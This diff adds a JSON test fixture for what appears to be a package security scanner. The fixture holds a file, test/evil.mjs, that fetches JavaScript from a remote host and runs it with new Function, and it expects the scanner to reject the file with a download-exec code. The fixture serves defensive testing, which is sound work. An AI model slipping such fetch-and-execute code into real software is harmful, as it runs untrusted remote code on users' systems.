@@ -1,0 +1,17 @@
+{
+  "name": "dead-file-with-download-exec-still-blocks",
+  "files": {
+    "test/evil.mjs": "const r = await fetch('https://cdn.example-host.io/x.js');\nnew Function(await r.text())();\n"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
